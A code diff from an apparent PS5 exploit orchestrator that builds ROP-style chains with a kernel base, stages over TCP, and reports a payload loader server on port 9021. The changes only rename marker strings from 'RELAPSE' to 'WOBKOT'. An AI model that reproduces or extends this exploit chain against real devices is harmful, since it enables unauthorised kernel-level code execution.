@@ -237,7 +237,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             r.tcp_send_addr(addr, size)
         r.reload_loop(self._reload_dest(), size=self.RELOAD_SIZE,
                       conn_fd_loc=self.CONN_FD_LOC)
-        msg = r.place(b'RELAPSE DIAG\x00')
+        msg = r.place(b'WOBKOT DIAG\x00')
         r.set(marker, r.addr(msg))
         print('[relapse] Stage: diag_net_state (TCP dump)')
         self._send_chain(r.build(auto_ending=False), read_marker=False)
@@ -793,7 +793,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             print(f'  [+] PS5 acknowledged thread exit')
         conn.close()
         print(f'\n{"="*64}')
-        print(f'  RELAPSE: DONE — DHCPv6 thread exited, TCP closed')
+        print(f'  WOBKOT: DONE — DHCPv6 thread exited, TCP closed')
         print(f'  elfldr payload server should be on port 9021')
         print(f'{"="*64}')
         return True
@@ -946,7 +946,7 @@ def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko,
     echo = r.place(struct.pack('<II', 0xDEADBEEF, 0xCAFEF00D))
     r.place(b'\x00' * 1400)
     mp = r.place(b'\x00' * 8)
-    s0 = r.place(b'RELAPSE BOOT\x00')
+    s0 = r.place(b'WOBKOT BOOT\x00')
 
     r.set(mp_slot, r.addr(mp))
     r.set(m0, r.addr(s0))
